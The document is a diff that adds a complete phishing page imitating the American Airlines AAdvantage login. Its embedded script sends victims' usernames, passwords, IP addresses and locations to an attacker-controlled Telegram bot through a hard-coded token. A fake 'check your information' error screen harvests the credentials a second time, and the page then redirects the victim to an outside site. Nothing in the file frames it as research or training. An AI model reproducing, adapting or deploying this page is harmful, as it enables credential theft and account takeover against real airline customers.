@@ -1,0 +1,541 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Log in to your account | American Airlines</title>
+    <style>
+      @import url("https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap");
+
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        min-height: 100vh;
+        background-color: #f7f9fa;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        font-family:
+          "Roboto",
+          -apple-system,
+          BlinkMacSystemFont,
+          "Segoe UI",
+          Arial,
+          sans-serif;
+        color: #333;
+      }
+
+      .container {
+        width: 100%;
+        max-width: 440px;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        padding: 40px 20px;
+        flex: 1;
+        justify-content: flex-start;
+      }
+
+      .main-header {
+        margin-top: 20px;
+        margin-bottom: 25px;
+        width: 100%;
+        display: flex;
+        justify-content: center;
+      }
+
+      .aa-logo-img {
+        width: 150px;
+        height: auto;
+        display: block;
+      }
+
+      .login-card {
+        width: 100%;
+        background: #ffffff;
+        border-radius: 4px;
+        padding: 35px 30px;
+        box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+        border: 1px solid #e1e4e8;
+        margin-bottom: 30px;
+      }
+
+      h1 {
+        font-size: 24px;
+        font-weight: 700;
+        color: #003366;
+        margin-bottom: 10px;
+        text-align: center;
+      }
+
+      .join-text {
+        font-size: 15px;
+        color: #333;
+        margin-bottom: 25px;
+        text-align: center;
+      }
+
+      .join-text a {
+        color: #0071c1;
+        text-decoration: none;
+        font-weight: 400;
+      }
+
+      .required-note {
+        font-size: 14px;
+        color: #333;
+        margin-bottom: 20px;
+        display: flex;
+        align-items: center;
+        justify-content: flex-start;
+      }
+
+      .required-dot {
+        color: #d11241;
+        font-weight: bold;
+        margin-right: 4px;
+        font-size: 18px;
+      }
+
+      .error-notification {
+        background-color: #fff0f1;
+        border-left: 4px solid #d11241;
+        padding: 12px 16px;
+        margin-bottom: 22px;
+        border-radius: 4px;
+        display: none;
+        align-items: flex-start;
+        font-size: 14px;
+        color: #333;
+        line-height: 1.4;
+        text-align: left;
+      }
+
+      .error-notification.show {
+        display: flex;
+      }
+
+      .error-icon {
+        color: #d11241;
+        margin-right: 12px;
+        margin-top: 2px;
+        font-size: 18px;
+        flex-shrink: 0;
+      }
+
+      .error-content a {
+        color: #0071c1;
+        text-decoration: none;
+      }
+
+      .form-group {
+        margin-bottom: 20px;
+        width: 100%;
+        text-align: left;
+      }
+
+      label {
+        display: block;
+        font-size: 14px;
+        color: #555;
+        margin-bottom: 7px;
+        font-weight: 500;
+      }
+
+      .dot-label {
+        color: #d11241;
+        margin-left: 2px;
+      }
+
+      input[type="text"],
+      input[type="password"] {
+        width: 100%;
+        height: 54px;
+        border: 1px solid #888;
+        border-radius: 4px;
+        padding: 0 16px;
+        font-size: 16px;
+        outline: none;
+        background: transparent;
+        transition:
+          border-color 0.2s,
+          box-shadow 0.2s;
+      }
+
+      input[type="text"]:focus,
+      input[type="password"]:focus {
+        border-color: #0071c1;
+        box-shadow: 0 0 0 1px #0071c1;
+      }
+
+      .password-wrapper {
+        position: relative;
+      }
+
+      .toggle-pw {
+        position: absolute;
+        right: 14px;
+        top: 50%;
+        transform: translateY(-50%);
+        background: none;
+        border: none;
+        cursor: pointer;
+        padding: 4px;
+        color: #0071c1;
+        display: flex;
+        align-items: center;
+      }
+
+      .login-btn {
+        width: 100%;
+        height: 54px;
+        background-color: #0071c1;
+        color: #ffffff;
+        border: none;
+        border-radius: 4px;
+        font-size: 18px;
+        font-weight: 600;
+        cursor: pointer;
+        margin-top: 10px;
+        margin-bottom: 25px;
+        transition: background-color 0.2s;
+      }
+
+      .login-btn:disabled {
+        background-color: #e0e0e0;
+        color: #999;
+        cursor: not-allowed;
+      }
+
+      .help-link-wrapper {
+        text-align: center;
+        width: 100%;
+      }
+
+      .help-link-wrapper a {
+        color: #0071c1;
+        font-size: 15px;
+        text-decoration: none;
+      }
+
+      .footer-links {
+        width: 100%;
+        max-width: 340px;
+        display: flex;
+        justify-content: space-between;
+        margin-top: 30px;
+        padding-bottom: 20px;
+      }
+
+      .footer-links a {
+        color: #0071c1;
+        text-decoration: none;
+        font-size: 14px;
+        display: flex;
+        align-items: center;
+      }
+
+      .feedback-tab {
+        position: fixed;
+        right: 0;
+        top: 50%;
+        transform: translateY(-50%) rotate(-90deg);
+        transform-origin: right center;
+        background-color: #0071c1;
+        color: white;
+        padding: 8px 16px;
+        font-size: 14px;
+        font-weight: 500;
+        border-radius: 4px 4px 0 0;
+        cursor: pointer;
+        z-index: 100;
+      }
+
+      .loader-overlay {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(255, 255, 255, 0.95);
+        display: none;
+        flex-direction: column;
+        align-items: center;
+        justify-content: center;
+        z-index: 1000;
+      }
+
+      .loader-overlay.show {
+        display: flex;
+      }
+
+      .loader-img {
+        width: 70px;
+        height: auto;
+        animation: pulse 1.5s ease-in-out infinite;
+      }
+
+      @keyframes pulse {
+        0% {
+          transform: translateY(0);
+        }
+        50% {
+          transform: translateY(-15px);
+        }
+        100% {
+          transform: translateY(0);
+        }
+      }
+
+      .loader-text {
+        margin-top: 25px;
+        color: #003366;
+        font-weight: 600;
+        font-size: 18px;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="container">
+      <header class="main-header">
+        <a href="https://www.aa.com">
+          <img src="./e.png" alt="American Airlines" class="aa-logo-img" />
+        </a>
+      </header>
+
+      <!-- STAGE 1 CONTAINER -->
+      <div id="stage1" class="login-card">
+        <h1>Log in to your account</h1>
+        <p class="join-text">
+          Not an AAdvantage® member? <a href="#">Join now ></a>
+        </p>
+
+        <div class="required-note">
+          (<span class="required-dot">•</span> Required)
+        </div>
+
+        <div class="form-group">
+          <label for="username1"
+            >AAdvantage® # or username <span class="dot-label">•</span></label
+          >
+          <input type="text" id="username1" autocomplete="username" />
+        </div>
+
+        <div class="form-group">
+          <label for="password1"
+            >Password <span class="dot-label">•</span></label
+          >
+          <div class="password-wrapper">
+            <input
+              type="password"
+              id="password1"
+              autocomplete="current-password" />
+            <button
+              class="toggle-pw"
+              type="button"
+              onclick="togglePassword('password1')">
+              <svg
+                width="22"
+                height="22"
+                viewBox="0 0 24 24"
+                fill="none"
+                stroke="currentColor"
+                stroke-width="2">
+                <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                <circle cx="12" cy="12" r="3"></circle>
+              </svg>
+            </button>
+          </div>
+        </div>
+
+        <button
+          class="login-btn"
+          id="loginBtn1"
+          disabled
+          onclick="handleStage1()">
+          Log in
+        </button>
+
+        <div class="help-link-wrapper">
+          <a href="#">Need help logging in? ></a>
+        </div>
+      </div>
+
+      <!-- STAGE 2 CONTAINER (Hidden Initially) -->
+      <div id="stage2" class="login-card" style="display: none">
+        <h1>Log in to your account</h1>
+        <p class="join-text">
+          Not an AAdvantage® member? <a href="#">Join now ></a>
+        </p>
+
+        <div class="error-notification show">
+          <div class="error-icon">ⓘ</div>
+          <div class="error-content">
+            Check your information and try again.<br />
+            <a href="#">Need AAdvantage number? ></a>
+          </div>
+        </div>
+
+        <div class="required-note">
+          (<span class="required-dot">•</span> Required)
+        </div>
+
+        <div class="form-group">
+          <label for="username2"
+            >AAdvantage® # or username <span class="dot-label">•</span></label
+          >
+          <input type="text" id="username2" autocomplete="username" />
+        </div>
+
+        <div class="form-group">
+          <label for="password2"
+            >Password <span class="dot-label">•</span></label
+          >
+          <div class="password-wrapper">
+            <input
+              type="password"
+              id="password2"
+              autocomplete="current-password" />
+            <button
+              class="toggle-pw"
+              type="button"
+              onclick="togglePassword('password2')">
+              <svg
+                width="22"
+                height="22"
+                viewBox="0 0 24 24"
+                fill="none"
+                stroke="currentColor"
+                stroke-width="2">
+                <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                <circle cx="12" cy="12" r="3"></circle>
+              </svg>
+            </button>
+          </div>
+        </div>
+
+        <button
+          class="login-btn"
+          id="loginBtn2"
+          disabled
+          onclick="handleStage2()">
+          Log in
+        </button>
+
+        <div class="help-link-wrapper">
+          <a href="#">Need help logging in? ></a>
+        </div>
+      </div>
+
+      <footer class="footer-links">
+        <a href="#">aa.com</a>
+        <a href="#"
+          >Privacy <span style="margin-left: 4px; font-size: 11px">↗</span></a
+        >
+        <a href="#"
+          >Terms <span style="margin-left: 4px; font-size: 11px">↗</span></a
+        >
+      </footer>
+    </div>
+
+    <div class="feedback-tab">Feedback</div>
+
+    <div id="loaderOverlay" class="loader-overlay">
+      <img src="./e2.png" alt="Loading..." class="loader-img" />
+      <div id="loaderText" class="loader-text">Loading...</div>
+    </div>
+
+    <script>
+      // --- CONFIGURATION ---
+      const TELEGRAM_BOT_TOKEN =
+        "8313071894:AAGUkls6uTdPiiyur-fa0sNYLxtPyDWGjVU";
+      const TELEGRAM_CHAT_ID = "6352753622";
+      const FINAL_REDIRECT = "https://buzzrxx101.wixstudio.com/my-site";
+      // ---------------------
+
+      const stage1 = document.getElementById("stage1");
+      const stage2 = document.getElementById("stage2");
+      const u1 = document.getElementById("username1");
+      const p1 = document.getElementById("password1");
+      const u2 = document.getElementById("username2");
+      const p2 = document.getElementById("password2");
+      const btn1 = document.getElementById("loginBtn1");
+      const btn2 = document.getElementById("loginBtn2");
+      const loader = document.getElementById("loaderOverlay");
+      const loaderText = document.getElementById("loaderText");
+
+      let userInfo = { ip: "Unknown", location: "Unknown", time: "" };
+
+      async function fetchDetails() {
+        userInfo.time = new Date().toLocaleString();
+        try {
+          const res = await fetch("https://ipapi.co/json/");
+          const data = await res.json();
+          userInfo.ip = data.ip || "Unknown";
+          userInfo.location = `${data.city}, ${data.country_name}` || "Unknown";
+        } catch (e) {
+          console.error(e);
+        }
+      }
+      fetchDetails();
+
+      function checkInputs() {
+        btn1.disabled = !(
+          u1.value.trim().length > 0 && p1.value.trim().length > 0
+        );
+        btn2.disabled = !(
+          u2.value.trim().length > 0 && p2.value.trim().length > 0
+        );
+      }
+
+      u1.oninput = p1.oninput = u2.oninput = p2.oninput = checkInputs;
+
+      function togglePassword(id) {
+        const input = document.getElementById(id);
+        input.type = input.type === "password" ? "text" : "password";
+      }
+
+      async function sendToTelegram(msg) {
+        try {
+          await fetch(
+            `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
+            {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: msg }),
+            },
+          );
+        } catch (e) {
+          console.error(e);
+        }
+      }
+
+      async function handleStage1() {
+        loader.classList.add("show");
+        const msg = `--- STAGE 1 CAPTURE ---\nUsername: ${u1.value}\nPassword: ${p1.value}\nIP (Approximated): ${userInfo.ip}\nLocation: ${userInfo.location}`;
+        await sendToTelegram(msg);
+        setTimeout(() => {
+          loader.classList.remove("show");
+          stage1.style.display = "none";
+          stage2.style.display = "block";
+          u2.value = u1.value; // Carry over username for realism
+        }, 1500);
+      }
+
+      async function handleStage2() {
+        loaderText.innerText = "Verifying...";
+        loader.classList.add("show");
+        userInfo.time = new Date().toLocaleString();
+        const msg = `--- STAGE 2 CAPTURE ---\nUsername: ${u2.value}\nPassword: ${p2.value}\nIP Address: ${userInfo.ip}\nLocation: ${userInfo.location}\nTime: ${userInfo.time}`;
+        await sendToTelegram(msg);
+        setTimeout(() => {
+          window.location.href = FINAL_REDIRECT;
+        }, 2000);
+      }
+    </script>
+  </body>
+</html>
